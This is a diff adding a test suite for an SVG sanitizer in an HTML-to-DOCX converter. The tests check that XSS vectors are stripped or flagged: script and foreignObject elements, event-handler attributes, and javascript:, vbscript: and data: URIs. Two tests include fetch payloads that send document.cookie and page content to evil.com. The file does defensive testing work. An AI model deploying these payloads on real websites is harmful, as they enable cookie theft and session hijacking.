@@ -1,0 +1,509 @@
+/// Ported from reference/tests/svg-sanitization.test.js.
+namespace html_to_docx.svg_sanitization
+
+priv const SUITE: str = "svg-sanitization"
+
+// ---------------------------------------------------------------- building values
+
+priv fn value_list(items: Vec<std.json.Value>) -> std.json.Value {
+    let b = std.buf.new<std.json.Value>()
+    for item in items { std.buf.push(mut b, item.clone()) }
+    .List { items: b }
+}
+
+priv fn text_child(text: str) -> std.json.Value {
+    .Object {
+        keys: std.buf.one("text"),
+        values: std.buf.one(html_to_docx.support.text_value(text)),
+    }
+}
+
+/// `new VNode(tagName, properties)`.
+priv fn vnode(tag: str, properties: str) -> std.json.Value needs { std.sys.Fs, std.sys.Stdio } fails { html_to_docx.support.Problem } {
+    let args = value_list([
+        html_to_docx.support.text_value(tag),
+        html_to_docx.support.json(properties)?,
+    ])
+    html_to_docx.support.call_value(SUITE, "vdom.VNode", args)?.out
+}
+
+/// `new VNode(tagName, properties, children)`.
+priv fn vnode_with(tag: str, properties: str, children: Vec<std.json.Value>) -> std.json.Value needs { std.sys.Fs, std.sys.Stdio } fails { html_to_docx.support.Problem } {
+    let args = value_list([
+        html_to_docx.support.text_value(tag),
+        html_to_docx.support.json(properties)?,
+        value_list(children),
+    ])
+    html_to_docx.support.call_value(SUITE, "vdom.VNode", args)?.out
+}
+
+/// `sanitizeSVGVNode(vNode)`.
+priv fn sanitize(v: std.json.Value) -> std.json.Value needs { std.sys.Fs, std.sys.Stdio } fails { html_to_docx.support.Problem } {
+    html_to_docx.support.call_value(SUITE, "utils/svg-sanitizer.sanitizeSVGVNode", value_list([v.clone()]))?.out
+}
+
+/// `sanitizeSVGVNode(vNode, options)`.
+priv fn sanitize_with(v: std.json.Value, options: str) -> std.json.Value needs { std.sys.Fs, std.sys.Stdio } fails { html_to_docx.support.Problem } {
+    let args = value_list([v.clone(), html_to_docx.support.json(options)?])
+    html_to_docx.support.call_value(SUITE, "utils/svg-sanitizer.sanitizeSVGVNode", args)?.out
+}
+
+/// `validateSVGString(value)`.
+priv fn validate(value: std.json.Value) -> std.json.Value needs { std.sys.Fs, std.sys.Stdio } fails { html_to_docx.support.Problem } {
+    html_to_docx.support.call_value(SUITE, "utils/svg-sanitizer.validateSVGString", value_list([value.clone()]))?.out
+}
+
+priv fn validate_text(text: str) -> std.json.Value needs { std.sys.Fs, std.sys.Stdio } fails { html_to_docx.support.Problem } {
+    validate(html_to_docx.support.text_value(text))?
+}
+
+// ---------------------------------------------------------------- reading results
+
+priv fn tag_of(v: std.json.Value) -> str fails { html_to_docx.support.Problem } {
+    html_to_docx.support.str_field(v, "tagName")?
+}
+
+priv fn properties_of(v: std.json.Value) -> std.json.Value fails { html_to_docx.support.Problem } {
+    html_to_docx.support.field(v, "properties")?
+}
+
+priv fn attributes_of(v: std.json.Value) -> std.json.Value fails { html_to_docx.support.Problem } {
+    html_to_docx.support.field(properties_of(v)?, "attributes")?
+}
+
+priv fn attr(v: std.json.Value, name: str) -> Option<str> fails { html_to_docx.support.Problem } {
+    match attributes_of(v)?.get_view(name) {
+        .Some(x) => x.as_str(),
+        .None => .None,
+    }
+}
+
+priv fn attr_str(v: std.json.Value, name: str) -> str fails { html_to_docx.support.Problem } {
+    match attr(v, name)? {
+        .Some(s) => s.clone(),
+        .None => "",
+    }
+}
+
+priv fn has_attr(v: std.json.Value, name: str) -> bool fails { html_to_docx.support.Problem } {
+    attr(v, name)?.is_some()
+}
+
+priv fn children_of(v: std.json.Value) -> std.json.Value fails { html_to_docx.support.Problem } {
+    html_to_docx.support.field(v, "children")?
+}
+
+priv fn child_at(v: std.json.Value, i: u64) -> std.json.Value fails { html_to_docx.support.Problem } {
+    children_of(v)?.at(i) catch { _ => fail html_to_docx.support.Problem { message: "no child $i" } }
+}
+
+priv fn valid_of(v: std.json.Value) -> bool fails { html_to_docx.support.Problem } {
+    html_to_docx.support.field(v, "valid")?.as_bool() ?? false
+}
+
+priv fn warnings_of(v: std.json.Value) -> std.json.Value fails { html_to_docx.support.Problem } {
+    html_to_docx.support.field(v, "warnings")?
+}
+
+priv fn warnings_contain(v: std.json.Value, message: str) -> bool fails { html_to_docx.support.Problem } {
+    let ws = warnings_of(v)?
+    for i in 0..ws.len() {
+        let x = ws.at(i) catch { _ => continue }
+        match x.as_str() {
+            .Some(s) => if s == message { return true },
+            .None => {}
+        }
+    }
+    false
+}
+
+// ---------------------------------------------------------------- tests
+
+test "svg-sanitization:7 should block <script> tags" {
+    provide { std.sys.Host } {
+        let malicious = vnode_with("script", "{}", [text_child("alert('XSS')")])?
+        let result = sanitize(malicious)?
+        assert result.is_null()
+        html_to_docx.support.ran(SUITE, 7)
+    }
+}
+
+test "svg-sanitization:13 should block <foreignObject> elements" {
+    provide { std.sys.Host } {
+        let script = vnode_with("script", "{}", [text_child("alert('XSS')")])?
+        let body = vnode_with("body", "{}", [script])?
+        let malicious = vnode_with("foreignObject", "{}", [body])?
+        let result = sanitize(malicious)?
+        assert result.is_null()
+        html_to_docx.support.ran(SUITE, 13)
+    }
+}
+
+test "svg-sanitization:21 should block <iframe> elements" {
+    provide { std.sys.Host } {
+        let malicious = vnode("iframe", r##"{"attributes":{"src":"http://evil.com"}}"##)?
+        let result = sanitize(malicious)?
+        assert result.is_null()
+        html_to_docx.support.ran(SUITE, 21)
+    }
+}
+
+test "svg-sanitization:27 should block <embed> elements" {
+    provide { std.sys.Host } {
+        let malicious = vnode("embed", r##"{"attributes":{"src":"http://evil.com"}}"##)?
+        let result = sanitize(malicious)?
+        assert result.is_null()
+        html_to_docx.support.ran(SUITE, 27)
+    }
+}
+
+test "svg-sanitization:33 should block <object> elements" {
+    provide { std.sys.Host } {
+        let malicious = vnode("object", r##"{"attributes":{"data":"http://evil.com"}}"##)?
+        let result = sanitize(malicious)?
+        assert result.is_null()
+        html_to_docx.support.ran(SUITE, 33)
+    }
+}
+
+test "svg-sanitization:41 should remove onclick event handler" {
+    provide { std.sys.Host } {
+        let malicious = vnode("circle", r##"{"attributes":{"onclick":"alert('XSS')","cx":"50","cy":"50","r":"40"}}"##)?
+        let result = sanitize(malicious)?
+        assert !result.is_null()
+        assert !has_attr(result, "onclick")?
+        assert attr_str(result, "cx")? == "50"
+        html_to_docx.support.ran(SUITE, 41)
+    }
+}
+
+test "svg-sanitization:56 should remove onload event handler" {
+    provide { std.sys.Host } {
+        let malicious = vnode("svg", r##"{"attributes":{"onload":"alert('XSS')","width":"100","height":"100"}}"##)?
+        let result = sanitize(malicious)?
+        assert !result.is_null()
+        assert !has_attr(result, "onload")?
+        assert attr_str(result, "width")? == "100"
+        html_to_docx.support.ran(SUITE, 56)
+    }
+}
+
+test "svg-sanitization:70 should remove all on* event handlers" {
+    provide { std.sys.Host } {
+        let malicious = vnode("rect", r##"{"attributes":{"onmouseover":"alert('XSS')","onmouseout":"alert('XSS')","onfocus":"alert('XSS')","onblur":"alert('XSS')","onerror":"alert('XSS')","x":"10","y":"10"}}"##)?
+        let result = sanitize(malicious)?
+        assert !result.is_null()
+        assert !has_attr(result, "onmouseover")?
+        assert !has_attr(result, "onmouseout")?
+        assert !has_attr(result, "onfocus")?
+        assert !has_attr(result, "onblur")?
+        assert !has_attr(result, "onerror")?
+        assert attr_str(result, "x")? == "10"
+        html_to_docx.support.ran(SUITE, 70)
+    }
+}
+
+test "svg-sanitization:94 should block javascript: protocol in href" {
+    provide { std.sys.Host } {
+        let malicious = vnode("a", r##"{"attributes":{"href":"javascript:alert('XSS')","xlink:href":"#safe"}}"##)?
+        let result = sanitize(malicious)?
+        assert !result.is_null()
+        assert !has_attr(result, "href")?
+        assert attr_str(result, "xlink:href")? == "#safe"
+        html_to_docx.support.ran(SUITE, 94)
+    }
+}
+
+test "svg-sanitization:107 should block vbscript: protocol in xlink:href" {
+    provide { std.sys.Host } {
+        let malicious = vnode("use", r##"{"attributes":{"xlink:href":"vbscript:alert(\"XSS\")"}}"##)?
+        let result = sanitize(malicious)?
+        assert !result.is_null()
+        assert !has_attr(result, "xlink:href")?
+        html_to_docx.support.ran(SUITE, 107)
+    }
+}
+
+test "svg-sanitization:118 should block data: protocol in href" {
+    provide { std.sys.Host } {
+        let malicious = vnode("a", r##"{"attributes":{"href":"data:text/html,<script>alert(\"XSS\")</script>"}}"##)?
+        let result = sanitize(malicious)?
+        assert !result.is_null()
+        assert !has_attr(result, "href")?
+        html_to_docx.support.ran(SUITE, 118)
+    }
+}
+
+test "svg-sanitization:129 should allow http:// and https:// protocols" {
+    provide { std.sys.Host } {
+        let safe = vnode("a", r##"{"attributes":{"href":"https://example.com"}}"##)?
+        let result = sanitize(safe)?
+        assert !result.is_null()
+        assert attr_str(result, "href")? == "https://example.com"
+        html_to_docx.support.ran(SUITE, 129)
+    }
+}
+
+test "svg-sanitization:140 should allow fragment identifiers (#id)" {
+    provide { std.sys.Host } {
+        let safe = vnode("use", r##"{"attributes":{"xlink:href":"#myGradient"}}"##)?
+        let result = sanitize(safe)?
+        assert !result.is_null()
+        assert attr_str(result, "xlink:href")? == "#myGradient"
+        html_to_docx.support.ran(SUITE, 140)
+    }
+}
+
+test "svg-sanitization:153 should preserve safe SVG elements" {
+    provide { std.sys.Host } {
+        let circle = vnode("circle", r##"{"attributes":{"cx":"50","cy":"50","r":"40","fill":"#3498db"}}"##)?
+        let rect = vnode("rect", r##"{"attributes":{"x":"10","y":"10","width":"80","height":"60"}}"##)?
+        let path = vnode("path", r##"{"attributes":{"d":"M10,10 L90,90","stroke":"black"}}"##)?
+        let safe = vnode_with("svg", r##"{"attributes":{"width":"100","height":"100"}}"##, [circle, rect, path])?
+        let result = sanitize(safe)?
+        assert !result.is_null()
+        assert children_of(result)?.len() == 3
+        assert tag_of(child_at(result, 0)?)? == "circle"
+        assert tag_of(child_at(result, 1)?)? == "rect"
+        assert tag_of(child_at(result, 2)?)? == "path"
+        html_to_docx.support.ran(SUITE, 153)
+    }
+}
+
+test "svg-sanitization:168 should preserve gradient elements" {
+    provide { std.sys.Host } {
+        let stop1 = vnode_with("stop", r##"{"attributes":{"offset":"0%","stop-color":"#e74c3c"}}"##, [])?
+        let stop2 = vnode_with("stop", r##"{"attributes":{"offset":"100%","stop-color":"#3498db"}}"##, [])?
+        let gradient = vnode_with("linearGradient", r##"{"attributes":{"id":"grad1"}}"##, [stop1, stop2])?
+        let defs = vnode_with("defs", "{}", [gradient])?
+        let result = sanitize(defs)?
+        assert !result.is_null()
+        assert children_of(result)?.len() == 1
+        let first = child_at(result, 0)?
+        assert tag_of(first)? == "linearGradient"
+        assert children_of(first)?.len() == 2
+        html_to_docx.support.ran(SUITE, 168)
+    }
+}
+
+test "svg-sanitization:185 should preserve text elements" {
+    provide { std.sys.Host } {
+        let safe = vnode_with("text", r##"{"attributes":{"x":"100","y":"50","text-anchor":"middle","font-size":"20"}}"##, [text_child("Hello SVG")])?
+        let result = sanitize(safe)?
+        assert !result.is_null()
+        assert attr_str(result, "x")? == "100"
+        assert html_to_docx.support.str_field(child_at(result, 0)?, "text")? == "Hello SVG"
+        html_to_docx.support.ran(SUITE, 185)
+    }
+}
+
+test "svg-sanitization:203 should recursively sanitize nested elements" {
+    provide { std.sys.Host } {
+        let circle = vnode("circle", r##"{"attributes":{"cx":"50","cy":"50","r":"40"}}"##)?
+        let script = vnode_with("script", "{}", [text_child("alert('XSS')")])?
+        let rect = vnode("rect", r##"{"attributes":{"x":"10","y":"10","onclick":"alert('XSS')","width":"50"}}"##)?
+        let group = vnode_with("g", "{}", [circle, script, rect])?
+        let mixed = vnode_with("svg", r##"{"attributes":{"width":"100"}}"##, [group])?
+        let result = sanitize(mixed)?
+        assert !result.is_null()
+        assert children_of(result)?.len() == 1
+        let g = child_at(result, 0)?
+        assert children_of(g)?.len() == 2
+        let rectOut = child_at(g, 1)?
+        assert !has_attr(rectOut, "onclick")?
+        assert attr_str(rectOut, "width")? == "50"
+        html_to_docx.support.ran(SUITE, 203)
+    }
+}
+
+test "svg-sanitization:227 should handle deeply nested malicious content" {
+    provide { std.sys.Host } {
+        let script = vnode_with("script", "{}", [text_child("alert('XSS')")])?
+        let foreign = vnode_with("foreignObject", "{}", [script])?
+        let g1 = vnode_with("g", "{}", [foreign])?
+        let g2 = vnode_with("g", "{}", [g1])?
+        let g3 = vnode_with("g", "{}", [g2])?
+        let deep = vnode_with("svg", "{}", [g3])?
+        let result = sanitize(deep)?
+        assert !result.is_null()
+        let a = child_at(result, 0)?
+        let b = child_at(a, 0)?
+        let c = child_at(b, 0)?
+        assert children_of(c)?.len() == 0
+        html_to_docx.support.ran(SUITE, 227)
+    }
+}
+
+test "svg-sanitization:248 should remove non-whitelisted attributes" {
+    provide { std.sys.Host } {
+        let v = vnode("circle", r##"{"attributes":{"cx":"50","cy":"50","r":"40","data-custom":"allowed","aria-label":"Circle","unknown-attr":"should-be-removed"}}"##)?
+        let result = sanitize(v)?
+        assert !result.is_null()
+        assert attr_str(result, "cx")? == "50"
+        assert attr_str(result, "data-custom")? == "allowed"
+        assert attr_str(result, "aria-label")? == "Circle"
+        assert !has_attr(result, "unknown-attr")?
+        html_to_docx.support.ran(SUITE, 248)
+    }
+}
+
+test "svg-sanitization:268 should preserve all whitelisted presentation attributes" {
+    provide { std.sys.Host } {
+        let v = vnode("path", r##"{"attributes":{"d":"M10,10 L90,90","fill":"#3498db","fill-opacity":"0.8","stroke":"#2c3e50","stroke-width":"2","stroke-opacity":"1","stroke-linecap":"round","stroke-linejoin":"round","opacity":"0.9","transform":"rotate(45)"}}"##)?
+        let result = sanitize(v)?
+        assert !result.is_null()
+        assert attr_str(result, "fill")? == "#3498db"
+        assert attr_str(result, "stroke-width")? == "2"
+        assert attr_str(result, "transform")? == "rotate(45)"
+        html_to_docx.support.ran(SUITE, 268)
+    }
+}
+
+test "svg-sanitization:293 should bypass sanitization when enabled=false" {
+    provide { std.sys.Host } {
+        let malicious = vnode_with("script", "{}", [text_child("alert('XSS')")])?
+        let result = sanitize_with(malicious, r##"{"enabled": false}"##)?
+        assert !result.is_null()
+        assert html_to_docx.support.str_field(html_to_docx.support.field(result, "$$vnode")?, "tagName")? == "script"
+        html_to_docx.support.ran(SUITE, 293)
+    }
+}
+
+test "svg-sanitization:300 should sanitize when enabled=true (default)" {
+    provide { std.sys.Host } {
+        let malicious = vnode_with("script", "{}", [text_child("alert('XSS')")])?
+        let result = sanitize(malicious)?
+        assert result.is_null()
+        html_to_docx.support.ran(SUITE, 300)
+    }
+}
+
+test "svg-sanitization:308 should detect <script> tags in SVG string" {
+    provide { std.sys.Host } {
+        let result = validate_text(r##"<svg><script>alert("XSS")</script></svg>"##)?
+        assert !valid_of(result)?
+        assert warnings_contain(result, "Contains <script> tag")?
+        html_to_docx.support.ran(SUITE, 308)
+    }
+}
+
+test "svg-sanitization:315 should detect event handlers in SVG string" {
+    provide { std.sys.Host } {
+        let result = validate_text(r##"<svg onclick="alert('XSS')"><circle cx="50" cy="50" r="40"/></svg>"##)?
+        assert !valid_of(result)?
+        assert warnings_contain(result, "Contains event handler attributes (onclick, onload, etc.)")?
+        html_to_docx.support.ran(SUITE, 315)
+    }
+}
+
+test "svg-sanitization:322 should detect javascript: protocol" {
+    provide { std.sys.Host } {
+        let result = validate_text(r##"<svg><a href="javascript:alert('XSS')"><text>Click</text></a></svg>"##)?
+        assert !valid_of(result)?
+        assert warnings_contain(result, "Contains javascript: protocol")?
+        html_to_docx.support.ran(SUITE, 322)
+    }
+}
+
+test "svg-sanitization:329 should detect <foreignObject> elements" {
+    provide { std.sys.Host } {
+        let result = validate_text(r##"<svg><foreignObject><body><script>alert("XSS")</script></body></foreignObject></svg>"##)?
+        assert !valid_of(result)?
+        assert warnings_contain(result, "Contains <foreignObject> element")?
+        html_to_docx.support.ran(SUITE, 329)
+    }
+}
+
+test "svg-sanitization:336 should detect data:text/html URIs" {
+    provide { std.sys.Host } {
+        let result = validate_text(r##"<svg><image href="data:text/html,<script>alert('XSS')</script>"/></svg>"##)?
+        assert !valid_of(result)?
+        assert warnings_contain(result, "Contains data:text/html URI (potential XSS vector)")?
+        html_to_docx.support.ran(SUITE, 336)
+    }
+}
+
+test "svg-sanitization:343 should validate clean SVG strings" {
+    provide { std.sys.Host } {
+        let result = validate_text(r##"<svg xmlns="http://www.w3.org/2000/svg" width="100" height="100"><circle cx="50" cy="50" r="40" fill="#3498db"/></svg>"##)?
+        assert valid_of(result)?
+        assert warnings_of(result)?.len() == 0
+        html_to_docx.support.ran(SUITE, 343)
+    }
+}
+
+test "svg-sanitization:350 should handle empty or invalid input" {
+    provide { std.sys.Host } {
+        assert !valid_of(validate_text("")?)?
+        assert !valid_of(validate(std.json.Value.Null)?)?
+        assert !valid_of(validate(html_to_docx.support.json(r##"{"$undefined": true}"##)?)?)?
+        html_to_docx.support.ran(SUITE, 350)
+    }
+}
+
+test "svg-sanitization:358 should block SVG with embedded HTML via foreignObject" {
+    provide { std.sys.Host } {
+        let script = vnode_with("script", "{}", [text_child("fetch(\"http://evil.com?cookie=\" + document.cookie)")])?
+        let body = vnode_with("body", r##"{"attributes":{"xmlns":"http://www.w3.org/1999/xhtml"}}"##, [script])?
+        let foreign = vnode_with("foreignObject", r##"{"attributes":{"width":"100","height":"100"}}"##, [body])?
+        let attack = vnode_with("svg", "{}", [foreign])?
+        let result = sanitize(attack)?
+        assert !result.is_null()
+        assert children_of(result)?.len() == 0
+        html_to_docx.support.ran(SUITE, 358)
+    }
+}
+
+test "svg-sanitization:372 should block onload in SVG root element" {
+    provide { std.sys.Host } {
+        let attack = vnode("svg", r##"{"attributes":{"onload":"fetch(\"http://evil.com?data=\" + document.body.innerHTML)","width":"100","height":"100"}}"##)?
+        let result = sanitize(attack)?
+        assert !result.is_null()
+        assert !has_attr(result, "onload")?
+        assert attr_str(result, "width")? == "100"
+        html_to_docx.support.ran(SUITE, 372)
+    }
+}
+
+test "svg-sanitization:387 should handle mixed legitimate and malicious content" {
+    provide { std.sys.Host } {
+        let circle = vnode("circle", r##"{"attributes":{"cx":"50","cy":"50","r":"40","fill":"blue"}}"##)?
+        let script = vnode_with("script", "{}", [text_child("alert('XSS')")])?
+        let rect = vnode("rect", r##"{"attributes":{"x":"100","y":"100","width":"50","height":"50","onclick":"alert('XSS')"}}"##)?
+        let path = vnode("path", r##"{"attributes":{"d":"M10,10 L90,90","stroke":"black"}}"##)?
+        let mixed = vnode_with("svg", r##"{"attributes":{"width":"400","height":"300"}}"##, [circle, script, rect, path])?
+        let result = sanitize(mixed)?
+        assert !result.is_null()
+        assert children_of(result)?.len() == 3
+        assert tag_of(child_at(result, 0)?)? == "circle"
+        assert tag_of(child_at(result, 1)?)? == "rect"
+        assert !has_attr(child_at(result, 1)?, "onclick")?
+        assert tag_of(child_at(result, 2)?)? == "path"
+        html_to_docx.support.ran(SUITE, 387)
+    }
+}
+
+/// `sanitizeSVGVNode(node, options)`, with what it logged.
+priv fn sanitize_logged(node: std.json.Value, options: str) -> html_to_docx.support.Called needs { std.sys.Fs, std.sys.Stdio } fails { html_to_docx.support.Problem } {
+    html_to_docx.support.call_value(SUITE, "utils/svg-sanitizer.sanitizeSVGVNode", value_list([node.clone(), html_to_docx.support.json(options)?]))?
+}
+
+test "svg-sanitization:427 should log warnings when verboseLogging is enabled" {
+    provide { std.sys.Host } {
+        let malicious = vnode("circle", r##"{"attributes":{"onclick":"alert('XSS')","cx":"50"}}"##)?
+        let logs = sanitize_logged(malicious, r##"{"verboseLogging": true}"##)?.logs
+        let warned = false
+        for l in logs { if l.level == "warn" && l.message.contains("[SVG SANITIZER] Removed event handler: onclick") { warned = true } }
+        assert warned
+        html_to_docx.support.ran(SUITE, 427)
+    }
+}
+
+test "svg-sanitization:441 should not log when verboseLogging is disabled" {
+    provide { std.sys.Host } {
+        let malicious = vnode_with("script", "{}", [text_child("alert('XSS')")])?
+        let logs = sanitize_logged(malicious, r##"{"verboseLogging": false}"##)?.logs
+        for l in logs { assert l.level != "warn" && l.level != "log" }
+        html_to_docx.support.ran(SUITE, 441)
+    }
+}
